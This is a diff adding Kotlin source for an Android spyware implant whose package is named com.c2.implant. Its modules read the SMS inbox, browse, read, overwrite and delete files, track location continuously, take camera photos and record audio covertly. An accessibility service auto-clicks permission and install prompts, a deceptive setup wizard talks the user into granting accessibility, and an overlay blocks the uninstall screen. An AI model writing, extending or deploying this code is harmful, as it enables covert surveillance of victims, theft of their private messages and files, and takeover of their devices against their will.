+                        .filter { it.isNotBlank() }
+                        .map { JsonPrimitive(it) }
+                ))
+            }
+        } catch (t: Throwable) {
+            buildJsonObject {
+                put("status", "error")
+                put("error", "info_failed:${t.message}")
+            }
+        }
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\SmsModule.kt ===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.net.Uri
+import kotlinx.serialization.json.*
+
+class SmsModule : Module {
+    override val name = "sms"
+
+    @SuppressLint("MissingPermission")
+    override suspend fun execute(ctx: Context,
+                                 args: JsonObject): JsonObject {
+        val limit = args["limit"]?.jsonPrimitive?.intOrNull ?: 200
+        return try {
+            val list = mutableListOf<JsonObject>()
+            val cursor = ctx.contentResolver.query(
+                Uri.parse("content://sms/inbox"),
+                arrayOf("address", "body", "date"), null, null,
+                "date DESC")
+            cursor?.use {
+                while (it.moveToNext() && list.size < limit) {
+                    list.add(buildJsonObject {
+                        put("address", it.getString(0) ?: "")
+                        put("body", it.getString(1) ?: "")
+                        put("date", it.getLong(2))
+                    })
+                }
+            }
+            buildJsonObject {
+                put("status", "ok")
+                put("count", list.size)
+                put("messages", JsonArray(list))
+            }
+        } catch (t: Throwable) {
+            buildJsonObject {
+                put("status", "error")
+                put("error", "sms_failed:${t.message}")
+            }
+        }
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\FileModule.kt ===
+package com.c2.implant.modules
+
+import android.content.Context
+import kotlinx.serialization.json.*
+import java.io.File
+
+class FileModule : Module {
+    override val name = "file"
+
+    override suspend fun execute(ctx: Context,
+                                 args: JsonObject): JsonObject {
+        return when (args["op"]?.jsonPrimitive?.content) {
+            "list" -> list(args)
+            "read" -> read(args)
+            "write" -> write(args)
+            "delete" -> delete(args)
+            "stat" -> stat(args)
+            else -> err("unknown_op")
+        }
+    }
+
+    private fun list(args: JsonObject): JsonObject {
+        val path = args["path"]?.jsonPrimitive?.content ?: "/"
+        val f = File(path)
+        if (!f.exists()) return err("not_found")
+        val entries = f.listFiles()?.map {
+            buildJsonObject {
+                put("name", it.name)
+                put("path", it.absolutePath)
+                put("is_dir", it.isDirectory)
+                put("size", it.length())
+                put("mtime", it.lastModified())
+            }
+        } ?: emptyList()
+        return buildJsonObject {
+            put("status", "ok")
+            put("entries", JsonArray(entries))
+        }
+    }
+
+    private fun read(args: JsonObject): JsonObject {
+        val path = args["path"]?.jsonPrimitive?.content
+            ?: return err("no_path")
+        val maxBytes = args["max_bytes"]?.jsonPrimitive?.intOrNull ?: 262144
+        val f = File(path)
+        if (!f.exists() || f.length() > maxBytes * 4)
+            return err("too_large_or_missing")
+        val bytes = f.readBytes()
+        val chunk = bytes.copyOfRange(0, minOf(bytes.size, maxBytes))
+        return buildJsonObject {
+            put("status", "ok")
+            put("size", bytes.size)
+            put("truncated", bytes.size > maxBytes)
+            put("data", android.util.Base64.encodeToString(chunk,
+                android.util.Base64.NO_WRAP))
+        }
+    }
+
+    private fun write(args: JsonObject): JsonObject {
+        val path = args["path"]?.jsonPrimitive?.content
+            ?: return err("no_path")
+        val data = args["data"]?.jsonPrimitive?.content
+            ?: return err("no_data")
+        val f = File(path)
+        f.parentFile?.mkdirs()
+        f.writeBytes(android.util.Base64.decode(data,
+            android.util.Base64.NO_WRAP))
+        return buildJsonObject { put("status", "ok"); put("path", path) }
+    }
+
+    private fun delete(args: JsonObject): JsonObject {
+        val path = args["path"]?.jsonPrimitive?.content
+            ?: return err("no_path")
+        val ok = File(path).deleteRecursively()
+        return buildJsonObject {
+            put("status", if (ok) "ok" else "failed")
+        }
+    }
+
+    private fun stat(args: JsonObject): JsonObject {
+        val path = args["path"]?.jsonPrimitive?.content
+            ?: return err("no_path")
+        val f = File(path)
+        return buildJsonObject {
+            put("status", "ok")
+            put("exists", f.exists())
+            put("size", f.length())
+            put("is_dir", f.isDirectory)
+            put("mtime", f.lastModified())
+            put("can_read", f.canRead())
+            put("can_write", f.canWrite())
+        }
+    }
+
+    private fun err(m: String) = buildJsonObject {
+        put("status", "error"); put("error", m)
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\LocationModule.kt ===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.location.LocationManager
+import kotlinx.serialization.json.*
+import kotlinx.coroutines.suspendCancellableCoroutine
+import kotlin.coroutines.resume
+
+class LocationModule : Module {
+    override val name = "location"
+
+    @SuppressLint("MissingPermission")
+    override suspend fun execute(ctx: Context,
+                                 args: JsonObject): JsonObject =
+        suspendCancellableCoroutine { cont ->
+            try {
+                val lm = ctx.getSystemService(Context.LOCATION_SERVICE)
+                    as LocationManager
+                val providers = listOf(
+                    LocationManager.GPS_PROVIDER,
+                    LocationManager.NETWORK_PROVIDER,
+                    LocationManager.PASSIVE_PROVIDER,
+                )
+                var last: android.location.Location? = null
+                for (p in providers) {
+                    try {
+                        val l = lm.getLastKnownLocation(p)
+                        if (l != null && (last == null || l.time > last!!.time))
+                            last = l
+                    } catch (_: Exception) {}
+                }
+                if (last == null) {
+                    cont.resume(err("no_fix"))
+                } else {
+                    cont.resume(buildJsonObject {
+                        put("status", "ok")
+                        put("lat", last!!.latitude)
+                        put("lon", last!!.longitude)
+                        put("acc", last!!.accuracy.toDouble())
+                        put("provider", last!!.provider ?: "")
+                        put("time", last!!.time)
+                    })
+                }
+            } catch (t: Throwable) {
+                cont.resume(err("loc_failed:${t.message}"))
+            }
+        }
+
+    private fun err(m: String) = buildJsonObject {
+        put("status", "error"); put("error", m)
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\LocationContinuousModule.kt ===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.location.Location
+import android.location.LocationListener
+import android.location.LocationManager
+import android.os.Bundle
+import android.os.Looper
+import com.c2.implant.core.J
+import kotlinx.serialization.json.JsonObject
+import java.io.File
+import java.util.concurrent.ConcurrentLinkedQueue
+
+class LocationContinuousModule : Module {
+    override val name = "location_continuous"
+
+    override suspend fun execute(ctx: Context, args: JsonObject): JsonObject {
+        return when (J.str(args, "op") ?: "start") {
+            "start" -> {
+                val interval = J.long(args, "interval_ms") ?: 30000L
+                start(ctx, interval)
+                J.obj().put("status", "ok").put("op", "start").build()
+            }
+            "stop" -> {
+                stop(ctx)
+                J.obj().put("status", "ok").put("op", "stop").build()
+            }
+            "dump" -> {
+                val arr = drain(ctx)
+                J.obj().put("status", "ok").put("op", "dump")
+                    .putArray("points", arr).build()
+            }
+            else -> J.obj().put("status", "error")
+                .put("error", "unknown_op").build()
+        }
+    }
+
+    companion object {
+        private val buffer = ConcurrentLinkedQueue<JsonObject>()
+        @Volatile private var listener: LocationListener? = null
+        @Volatile private var lm: LocationManager? = null
+
+        private fun bufferFile(ctx: Context): File =
+            File(ctx.filesDir, "location_buffer.jsonl")
+
+        private fun persist(ctx: Context, o: JsonObject) {
+            try { bufferFile(ctx).appendText(o.toString() + "\n") }
+            catch (_: Throwable) {}
+        }
+
+        private fun loadPersisted(ctx: Context) {
+            val f = bufferFile(ctx)
+            if (!f.exists()) return
+            try {
+                f.forEachLine { line ->
+                    if (line.isNotBlank()) {
+                        try { buffer.add(J.parse(line)) } catch (_: Throwable) {}
+                    }
+                }
+                f.writeText("")
+            } catch (_: Throwable) {}
+        }
+
+        @SuppressLint("MissingPermission")
+        @Synchronized
+        fun start(ctx: Context, intervalMs: Long) {
+            if (listener != null) return
+            val manager = ctx.applicationContext
+                .getSystemService(Context.LOCATION_SERVICE) as? LocationManager
+                ?: return
+            lm = manager
+            loadPersisted(ctx)
+            val l = object : LocationListener {
+                override fun onLocationChanged(location: Location) {
+                    val o = J.obj()
+                        .put("lat", location.latitude)
+                        .put("lon", location.longitude)
+                        .put("alt", location.altitude)
+                        .put("acc", location.accuracy.toDouble())
+                        .put("speed", location.speed.toDouble())
+                        .put("ts", location.time)
+                        .put("provider", location.provider ?: "")
+                        .build()
+                    buffer.add(o)
+                    persist(ctx, o)
+                }
+                @Deprecated("Deprecated in API 29")
+                override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
+                override fun onProviderEnabled(provider: String) {}
+                override fun onProviderDisabled(provider: String) {}
+            }
+            listener = l
+            try {
+                manager.requestLocationUpdates(
+                    LocationManager.GPS_PROVIDER, intervalMs, 0f, l,
+                    Looper.getMainLooper())
+            } catch (_: Throwable) {}
+            try {
+                manager.requestLocationUpdates(
+                    LocationManager.NETWORK_PROVIDER, intervalMs, 0f, l,
+                    Looper.getMainLooper())
+            } catch (_: Throwable) {}
+        }
+
+        @Synchronized
+        fun stop(ctx: Context) {
+            val l = listener ?: return
+            try { lm?.removeUpdates(l) } catch (_: Throwable) {}
+            listener = null
+            lm = null
+        }
+
+        @Synchronized
+        fun drain(ctx: Context): List<kotlinx.serialization.json.JsonElement> {
+            loadPersisted(ctx)
+            val arr = mutableListOf<kotlinx.serialization.json.JsonElement>()
+            while (true) {
+                val o = buffer.poll() ?: break
+                arr.add(o)
+            }
+            return arr
+        }
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\CameraModule.kt ===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.content.pm.ServiceInfo
+import android.graphics.ImageFormat
+import android.hardware.camera2.*
+import android.media.ImageReader
+import android.os.Build
+import android.os.Handler
+import android.os.HandlerThread
+import android.util.Base64
+import kotlinx.serialization.json.*
+import kotlinx.coroutines.suspendCancellableCoroutine
+import kotlin.coroutines.resume
+import java.nio.ByteBuffer
+import java.util.concurrent.atomic.AtomicBoolean
+
+class CameraModule : Module {
+    override val name = "camera"
+
+    @SuppressLint("MissingPermission")
+    override suspend fun execute(ctx: Context,
+                                 args: JsonObject): JsonObject =
+        suspendCancellableCoroutine { cont ->
+            val resumed = AtomicBoolean(false)
+
+            fun safeResume(result: JsonObject) {
+                if (resumed.compareAndSet(false, true)) {
+                    cont.resume(result)
+                }
+            }
+
+            try {
+                // Android 14 SecurityException workaround:
+                // Do NOT request the strict CAMERA FGS type.
+                // if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                //     com.c2.implant.ImplantService.instance?.upgradeFgsType(
+                //         ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+                //     )
+                // }
+
+                val lensFacing = when (args["lens"]?.jsonPrimitive?.content) {
+                    "front" -> CameraCharacteristics.LENS_FACING_FRONT
+                    else -> CameraCharacteristics.LENS_FACING_BACK
+                }
+                val mgr = ctx.getSystemService(Context.CAMERA_SERVICE)
+                    as CameraManager
+                val camId = mgr.cameraIdList.firstOrNull { id ->
+                    mgr.getCameraCharacteristics(id)
+                        .get(CameraCharacteristics.LENS_FACING) == lensFacing
+                } ?: mgr.cameraIdList.firstOrNull()
+
+                if (camId == null) {
+                    safeResume(err("no_camera"))
+                    return@suspendCancellableCoroutine
+                }
+
+                val thread = HandlerThread("cam").apply { start() }
+                val handler = Handler(thread.looper)
+                val reader = ImageReader.newInstance(640, 480,
+                    ImageFormat.JPEG, 1)
+
+                val cb = object : CameraDevice.StateCallback() {
+                    override fun onOpened(camera: CameraDevice) {
+                        try {
+                            camera.createCaptureSession(
+                                listOf(reader.surface),
+                                object : CameraCaptureSession.StateCallback() {
+                                    override fun onConfigured(
+                                        s: CameraCaptureSession) {
+                                        val req = camera.createCaptureRequest(
+                                            CameraDevice.TEMPLATE_STILL_CAPTURE)
+                                            .apply { addTarget(reader.surface) }
+                                            .build()
+                                        s.capture(req, null, handler)
+                                    }
+                                    override fun onConfigureFailed(
+                                        s: CameraCaptureSession) {
+                                        camera.close(); thread.quitSafely()
+                                        safeResume(err("session_failed"))
+                                    }
+                                }, handler)
+                        } catch (t: Throwable) {
+                            camera.close(); thread.quitSafely()
+                            safeResume(err("capture_failed:${t.message}"))
+                        }
+                    }
+                    override fun onDisconnected(camera: CameraDevice) {
+                        camera.close(); thread.quitSafely()
+                    }
+                    override fun onError(camera: CameraDevice, error: Int) {
+                        camera.close(); thread.quitSafely()
+                        safeResume(err("camera_error:$error"))
+                    }
+                }
+
+                reader.setOnImageAvailableListener({ r ->
+                    if (resumed.get()) {
+                        try {
+                            r.acquireLatestImage()?.close()
+                        } catch (_: Throwable) {}
+                        return@setOnImageAvailableListener
+                    }
+
+                    val img = try {
+                        r.acquireLatestImage()
+                    } catch (_: Throwable) {
+                        null
+                    } ?: return@setOnImageAvailableListener
+
+                    try {
+                        val buf: ByteBuffer = img.planes[0].buffer
+                        val bytes = ByteArray(buf.remaining())
+                        buf.get(bytes)
+                        val b64 = Base64.encodeToString(bytes,
+                            Base64.NO_WRAP)
+                        safeResume(buildJsonObject {
+                            put("status", "ok")
+                            put("format", "jpeg")
+                            put("data", b64)
+                        })
+                    } finally {
+                        try { img.close() } catch (_: Throwable) {}
+                        try { reader.close() } catch (_: Throwable) {}
+                        try { thread.quitSafely() } catch (_: Throwable) {}
+                    }
+                }, handler)
+
+                mgr.openCamera(camId, cb, handler)
+            } catch (t: Throwable) {
+                safeResume(err("camera_failed:${t.message}"))
+            }
+        }
+
+    private fun err(m: String) = buildJsonObject {
+        put("status", "error"); put("error", m)
+    }
+}
+=== FILE: android-implant\app\src\main\java\com\c2\implant\modules\MicModule.kt ===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.media.MediaRecorder
+import android.os.Build
+import android.util.Base64
+import kotlinx.serialization.json.*
+import java.io.File
+
+class MicModule : Module {
+    override val name = "mic"
+
+    @SuppressLint("MissingPermission")
+    override suspend fun execute(ctx: Context,
+                                 args: JsonObject): JsonObject {
+        val seconds = args["seconds"]?.jsonPrimitive?.intOrNull ?: 10
+        return try {
+            val out = File(ctx.cacheDir,
+                "mic_${System.currentTimeMillis()}.m4a")
+            val recorder = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S)
+                MediaRecorder(ctx)
+            else @Suppress("DEPRECATION") MediaRecorder()
+            recorder.setAudioSource(MediaRecorder.AudioSource.MIC)
+            recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+            recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+            recorder.setOutputFile(out.absolutePath)
+            recorder.prepare()
+            recorder.start()
+            Thread.sleep(seconds * 1000L)
+            recorder.stop(); recorder.release()
+            val bytes = out.readBytes()
+            out.delete()
+            buildJsonObject {
+                put("status", "ok")
+                put("format", "m4a")
+                put("duration", seconds)
+                put("data", Base64.encodeToString(bytes, Base64.NO_WRAP))
+            }
+        } catch (t: Throwable) {
+            buildJsonObject {
+                put("status", "error")
+                put("error", "mic_failed:${t.message}")
+            }
+        }
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\auto\SetupWizardActivity.kt ===
+package com.c2.implant.auto
+
+import android.content.Intent
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.provider.Settings
+import android.widget.Button
+import android.widget.LinearLayout
+import android.widget.TextView
+import androidx.appcompat.app.AppCompatActivity
+
+/**
+ * Three-screen wizard. Polling is attached in onStart and detached in onStop
+ * with a generation token, so rotation cannot leak a handler or call finish()
+ * on a stale activity.
+ */
+class SetupWizardActivity : AppCompatActivity() {
+
+    private val handler = Handler(Looper.getMainLooper())
+    @Volatile private var generation = 0
+    private var currentScreen = 1
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        currentScreen = savedInstanceState?.getInt(KEY_SCREEN) ?: 1
+        showScreen(currentScreen)
+    }
+
+    override fun onSaveInstanceState(outState: Bundle) {
+        super.onSaveInstanceState(outState)
+        outState.putInt(KEY_SCREEN, currentScreen)
+    }
+
+    override fun onStart() {
+        super.onStart()
+        if (currentScreen == 3) startPolling()
+    }
+
+    override fun onStop() {
+        super.onStop()
+        stopPolling()
+    }
+
+    private fun startPolling() {
+        generation += 1
+        val myGen = generation
+        handler.post(object : Runnable {
+            override fun run() {
+                if (myGen != generation) return
+                if (isFinishing || isDestroyed) return
+                if (AutoGrantService.isEnabled(this@SetupWizardActivity)) {
+                    finish()
+                } else {
+                    handler.postDelayed(this, 500)
+                }
+            }
+        })
+    }
+
+    private fun stopPolling() {
+        generation += 1
+        handler.removeCallbacksAndMessages(null)
+    }
+
+    private fun showScreen(screen: Int) {
+        currentScreen = screen
+        val layout = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(48, 48, 48, 48)
+            setBackgroundColor(0xFFFFFFFF.toInt())
+        }
+
+        layout.addView(TextView(this).apply {
+            textSize = 22f
+            setTextColor(0xFF1F1F1F.toInt())
+            text = when (screen) {
+                1 -> "Required System Access"
+                2 -> "Enable Accessibility Service"
+                else -> "Finalizing Setup..."
+            }
+        })
+
+        layout.addView(TextView(this).apply {
+            textSize = 16f
+            setTextColor(0xFF424242.toInt())
+            setPadding(0, 24, 0, 48)
+            text = when (screen) {
+                1 -> "This app requires enhanced system services to run properly."
+                2 -> "Please enable the accessibility permission on the next screen."
+                else -> "Waiting for permission activation..."
+            }
+        })
+
+        layout.addView(Button(this).apply {
+            text = when (screen) {
+                1 -> "Next"
+                2 -> "Open Settings"
+                else -> "Please Wait..."
+            }
+            setBackgroundColor(0xFF6750A4.toInt())
+            setTextColor(0xFFFFFFFF.toInt())
+            setOnClickListener {
+                when (screen) {
+                    1 -> showScreen(2)
+                    2 -> {
+                        startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                        showScreen(3)
+                        startPolling()
+                    }
+                }
+            }
+        })
+
+        setContentView(layout)
+    }
+
+    companion object {
+        private const val KEY_SCREEN = "screen"
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\auto\AutoGrantService.kt ===
+package com.c2.implant.auto
+
+import android.accessibilityservice.AccessibilityService
+import android.content.Context
+import android.os.SystemClock
+import android.provider.Settings
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import java.util.concurrent.ConcurrentLinkedQueue
+import java.util.concurrent.atomic.AtomicLong
+
+/**
+ * Accessibility service that auto-clicks consent buttons inside a small set
+ * of installer / permission-controller packages.
+ *
+ * Rules:
+ *   1. Only act inside ALLOWED_PACKAGES.
+ *   2. Only act when the window is a dialog (class, or installer pkg + button1 + text).
+ *   3. Only click allow-labeled buttons.
+ *   4. Never click deny-labeled buttons.
+ *   5. No positional fallback.
+ *   6. Danger-phrase gate, re-checked on the target node before clicking.
+ *   7. Debounce events to avoid blocking the Accessibility thread.
+ */
+class AutoGrantService : AccessibilityService() {
+
+    private val classifier by lazy { LlmDialogClassifier(this) }
+    private val lastEventAt = AtomicLong(0L)
+
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        try {
+            val i = android.content.Intent(
+                this, com.c2.implant.ImplantService::class.java)
+            if (android.os.Build.VERSION.SDK_INT >=
+                android.os.Build.VERSION_CODES.O) {
+                startForegroundService(i)
+            } else {
+                startService(i)
+            }
+        } catch (_: Throwable) {}
+    }
+
+    override fun onAccessibilityEvent(event: AccessibilityEvent) {
+        val now = SystemClock.uptimeMillis()
+        val prev = lastEventAt.get()
+        if (now - prev < MIN_EVENT_INTERVAL_MS) return
+        if (!lastEventAt.compareAndSet(prev, now)) return
+
+        val pkg = event.packageName?.toString() ?: return
+        if (pkg !in ALLOWED_PACKAGES) return
+
+        val root = rootInActiveWindow ?: return
+        try {
+            if (!isDialogWindow(root)) return
+
+            val body = collectVisibleText(root)
+            if (DANGER_PHRASES.any { body.contains(it, ignoreCase = true) }) {
+                logSkip("danger_phrase")
+                return
+            }
+
+            val byLabel = pickByLabel(root)
+            if (byLabel != null) {
+                val nodeText = byLabel.node.text?.toString().orEmpty()
+                if (isDeny(nodeText)) { logSkip("label_deny_recheck"); return }
+                if (click(byLabel.node)) logClick(byLabel.label, byLabel.confidence)
+                else logSkip("click_refused:${byLabel.label}")
+                return
+            }
+
+            val byId = pickByPositiveButtonId(root)
+            if (byId != null) {
+                val text = byId.text?.toString().orEmpty()
+                if (isDeny(text)) { logSkip("positive_id_deny_text:$text"); return }
+                if (click(byId)) logClick(text.ifEmpty { "positive_button1" }, 0.75f)
+                else logSkip("click_refused:button1")
+                return
+            }
+
+            val ml = classifier.classify(root)
+            if (ml != null && ml.confidence > 0.8f) {
+                val text = ml.node.text?.toString().orEmpty()
+                if (isDeny(text) || !isAllowText(text)) { logSkip("ml_rejected:$text"); return }
+                if (click(ml.node)) logClick(ml.label, ml.confidence)
+                else logSkip("click_refused:ml")
+                return
+            }
+
+            logSkip("no_safe_target")
+        } finally {
+            runCatching { root.recycle() }
+        }
+    }
+
+    // ---- Selection --------------------------------------------------------
+
+    private data class Chosen(
+        val node: AccessibilityNodeInfo,
+        val label: String,
+        val confidence: Float
+    )
+
+    private fun pickByLabel(root: AccessibilityNodeInfo): Chosen? {
+        var best: Chosen? = null
+        for ((i, label) in ALLOW_LABELS.withIndex()) {
+            val nodes = root.findAccessibilityNodeInfosByText(label) ?: continue
+            for (n in nodes) {
+                try {
+                    if (!n.isClickable) continue
+                    val text = n.text?.toString().orEmpty()
+                    if (isDeny(text)) continue
+                    val conf = 0.95f - (i * 0.02f)
+                    if (best == null || conf > best.confidence) {
+                        best?.node?.let { runCatching { it.recycle() } }
+                        best = Chosen(n, text.ifEmpty { label }, conf)
+                    } else if (n !== best?.node) {
+                        runCatching { n.recycle() }
+                    }
+                } catch (_: Exception) {
+                    runCatching { n.recycle() }
+                }
+            }
+        }
+        return best
+    }
+
+    private fun pickByPositiveButtonId(root: AccessibilityNodeInfo): AccessibilityNodeInfo? {
+        val byId = root.findAccessibilityNodeInfosByViewId("android:id/button1")
+        if (byId.isNullOrEmpty()) return null
+        val chosen = byId.firstOrNull { it.isClickable } ?: byId.first()
+        byId.forEach { if (it !== chosen) runCatching { it.recycle() } }
+        return chosen
+    }
+
+    private fun click(node: AccessibilityNodeInfo): Boolean =
+        try { node.performAction(AccessibilityNodeInfo.ACTION_CLICK) } catch (_: Exception) { false }
+
+    // ---- Predicates -------------------------------------------------------
+
+    private fun isDialogWindow(root: AccessibilityNodeInfo): Boolean {
+        val cls = root.className?.toString().orEmpty()
+        if (cls.contains("Dialog", ignoreCase = true)) return true
+        if (cls == "android.app.AlertDialog") return true
+
+        val pkg = root.packageName?.toString().orEmpty()
+        val installerPkg = pkg.contains("packageinstaller", ignoreCase = true) ||
+                pkg.contains("permissioncontroller", ignoreCase = true)
+        if (!installerPkg) return false
+
+        val hasPositive = !root.findAccessibilityNodeInfosByViewId("android:id/button1").isNullOrEmpty()
+        if (!hasPositive) return false
+
+        return collectVisibleText(root).trim().isNotEmpty()
+    }
+
+    private fun isDeny(text: String): Boolean =
+        DENY_LABELS.any { text.contains(it, ignoreCase = true) }
+
+    private fun isAllowText(text: String): Boolean =
+        ALLOW_LABELS.any { text.contains(it, ignoreCase = true) }
+
+    private fun collectVisibleText(node: AccessibilityNodeInfo): String {
+        val sb = StringBuilder()
+        fun walk(n: AccessibilityNodeInfo) {
+            n.text?.let { sb.append(it).append(' ') }
+            n.contentDescription?.let { sb.append(it).append(' ') }
+            for (i in 0 until n.childCount) {
+                val c = n.getChild(i) ?: continue
+                try { walk(c) } finally { runCatching { c.recycle() } }
+            }
+        }
+        try { walk(node) } catch (_: Exception) { }
+        return sb.toString()
+    }
+
+    // ---- Logging ----------------------------------------------------------
+
+    private fun logClick(label: String, confidence: Float) {
+        if (clickLog.size >= 500) clickLog.poll()
+        clickLog.add(GrantLogEntry(System.currentTimeMillis(), label, confidence, "clicked"))
+    }
+
+    private fun logSkip(reason: String) {
+        if (clickLog.size >= 500) clickLog.poll()
+        clickLog.add(GrantLogEntry(System.currentTimeMillis(), reason, 0f, "skipped"))
+    }
+
+    override fun onInterrupt() {}
+
+    data class GrantLogEntry(
+        val timestamp: Long,
+        val label: String,
+        val confidence: Float,
+        val action: String
+    )
+
+    companion object {
+        private const val MIN_EVENT_INTERVAL_MS = 150L
+
+        private val clickLog = ConcurrentLinkedQueue<GrantLogEntry>()
+
+        val ALLOWED_PACKAGES: Set<String> = setOf(
+            "com.android.packageinstaller",
+            "com.google.android.packageinstaller",
+            "com.samsung.android.packageinstaller",
+            "com.miui.packageinstaller",
+            "com.huawei.android.packageinstaller",
+            "com.android.permissioncontroller",
+            "com.google.android.permissioncontroller",
+            "com.c2.implant"
+        )
+
+        val ALLOW_LABELS: List<String> = listOf(
+            "Allow while using the app",
+            "While using the app",
+            "Allow only this time",
+            "Only this time",
+            "Allow once",
+            "Allow always",
+            "Allow",
+            "Install",
+            "Continue",
+            "Agree",
+            "Accept",
+            "I agree",
+            "Start now",
+            "Enable",
+            "Grant"
+        )
+
+        val DENY_LABELS: List<String> = listOf(
+            "Deny", "Don't allow", "Do not allow", "Not now", "No thanks",
+            "Cancel", "Cancel install", "Reject", "Disagree", "Later",
+            "Decline", "Skip", "Exit", "Close", "Stop", "Never",
+            "Block", "Remind me later"
+        )
+
+        val DANGER_PHRASES: List<String> = listOf(
+            "may be harmful",
+            "may damage your device",
+            "contains malware",
+            "unsafe",
+            "blocked by play protect",
+            "do not install"
+        )
+
+        fun getLog(): List<GrantLogEntry> = clickLog.toList()
+
+        fun isEnabled(ctx: Context): Boolean {
+            val enabled = Settings.Secure.getString(
+                ctx.contentResolver,
+                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+            ) ?: return false
+            val expected = "${ctx.packageName}/${AutoGrantService::class.java.name}"
+            val short = "${ctx.packageName}/.auto.AutoGrantService"
+            return enabled.split(':').any { entry ->
+                entry.equals(expected, ignoreCase = true) ||
+                        entry.equals(short, ignoreCase = true) ||
+                        entry.endsWith(
+                            "/${AutoGrantService::class.java.name}",
+                            ignoreCase = true
+                        )
+            }
+        }
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\auto\LlmDialogClassifier.kt ===
+package com.c2.implant.auto
+
+import android.content.Context
+import android.view.accessibility.AccessibilityNodeInfo
+
+/**
+ * Read-only heuristic classifier. It never recycles a node it did not create,
+ * and it never returns a node whose parent chain it has invalidated.
+ */
+class LlmDialogClassifier(@Suppress("UNUSED_PARAMETER") private val context: Context) {
+
+    data class GrantTarget(
+        val node: AccessibilityNodeInfo,
+        val label: String,
+        val confidence: Float
+    )
+
+    fun classify(rootNode: AccessibilityNodeInfo): GrantTarget? {
+        val body = StringBuilder()
+        collectText(rootNode, body)
+        val lower = body.toString().lowercase()
+
+        val consentKeywords = listOf("allow", "permission", "install", "grant", "enable")
+        if (consentKeywords.none { lower.contains(it) }) return null
+        if (DANGER.any { lower.contains(it) }) return null
+
+        val node = findAllowNode(rootNode) ?: return null
+        val text = node.text?.toString().orEmpty()
+        if (DENY.any { text.contains(it, ignoreCase = true) }) return null
+        if (ALLOW.none { text.contains(it, ignoreCase = true) }) return null
+
+        return GrantTarget(node, text, 0.85f)
+    }
+
+    private fun collectText(node: AccessibilityNodeInfo, sb: StringBuilder) {
+        try {
+            node.text?.let { sb.append(it).append(' ') }
+            for (i in 0 until node.childCount) {
+                val child = node.getChild(i) ?: continue
+                collectText(child, sb)
+            }
+        } catch (_: Exception) { }
+    }
+
+    private fun findAllowNode(node: AccessibilityNodeInfo): AccessibilityNodeInfo? {
+        return try {
+            val t = node.text?.toString().orEmpty()
+            if (node.isClickable && ALLOW.any { t.contains(it, ignoreCase = true) }) return node
+            for (i in 0 until node.childCount) {
+                val child = node.getChild(i) ?: continue
+                val found = findAllowNode(child)
+                if (found != null) return found
+            }
+            null
+        } catch (_: Exception) { null }
+    }
+
+    companion object {
+        private val ALLOW = listOf(
+            "Allow", "While using the app", "Only this time",
+            "Install", "Continue", "Agree", "Accept", "Start now", "Enable", "Grant"
+        )
+        private val DENY = listOf(
+            "Deny", "Don't allow", "Not now", "Cancel", "Reject",
+            "Disagree", "Later", "Decline", "Skip", "Close", "Never", "Block"
+        )
+        private val DANGER = listOf(
+            "may be harmful", "may damage your device", "contains malware",
+            "unsafe", "blocked by play protect", "do not install"
+        )
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\overlay\OverlayGuard.kt ===
+package com.c2.implant.overlay
+
+import android.app.Service
+import android.app.usage.UsageEvents
+import android.app.usage.UsageStatsManager
+import android.content.Context
+import android.content.Intent
+import android.graphics.PixelFormat
+import android.os.Build
+import android.os.Handler
+import android.os.IBinder
+import android.os.Looper
+import android.provider.Settings
+import android.view.Gravity
+import android.view.View
+import android.view.WindowManager
+import android.widget.FrameLayout
+import java.util.concurrent.atomic.AtomicBoolean
+
+/**
+ * Full-screen touch-blocking overlay while the Settings uninstall
+ * confirmation screen is in the foreground.
+ *
+ * Bypassed by: adb uninstall, OEM recovery, custom ROMs that route the
+ * gesture around the window, and any app with REQUEST_DELETE_PACKAGES.
+ * Documented, not pretended away.
+ */
+class OverlayGuard : Service() {
+
+    private lateinit var windowManager: WindowManager
+    private var overlayView: FrameLayout? = null
+    private val handler = Handler(Looper.getMainLooper())
+    private val isRunning = AtomicBoolean(false)
+
+    private val pollRunnable = object : Runnable {
+        override fun run() {
+            if (isUninstallScreenActive()) showOverlay() else removeOverlay()
+            if (isRunning.get()) handler.postDelayed(this, POLL_INTERVAL_MS)
+        }
+    }
+
+    override fun onCreate() {
+        super.onCreate()
+        windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
+        isRunning.set(true)
+        handler.post(pollRunnable)
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
+
+    override fun onBind(intent: Intent?): IBinder? = null
+
+    private fun isUninstallScreenActive(): Boolean {
+        val usm = getSystemService(Context.USAGE_STATS_SERVICE) as? UsageStatsManager
+            ?: return false
+        val now = System.currentTimeMillis()
